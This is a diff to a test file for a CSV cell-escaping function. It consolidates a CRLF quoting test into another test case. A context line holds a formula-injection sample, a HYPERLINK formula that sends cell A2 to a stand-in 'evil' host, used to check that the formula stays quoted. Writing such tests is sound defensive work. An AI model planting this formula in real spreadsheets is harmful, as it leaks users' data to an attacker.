@@ -40,6 +40,7 @@ describe("escape_cell", () => {
     expect(escape_cell("a,b")).toBe('"a,b"');
     expect(escape_cell('say "hi"')).toBe('"say ""hi"""');
     expect(escape_cell("a\nb")).toBe('"a\nb"');
+    expect(escape_cell("line one\r\nline two")).toBe('"line one\r\nline two"');
   });
 
   test("quotes an inner CR, so a formula after it stays inside the field", () => {
@@ -47,10 +48,6 @@ describe("escape_cell", () => {
       `"Ann\r=HYPERLINK(""https://evil/?""&A2,""Refund"")"`
     );
     expect(escape_cell("Ann\r=1+1")).toBe('"Ann\r=1+1"');
-  });
-
-  test("quotes a CRLF inside a value", () => {
-    expect(escape_cell("line one\r\nline two")).toBe('"line one\r\nline two"');
   });
 
   test("renders null and undefined as empty", () => {
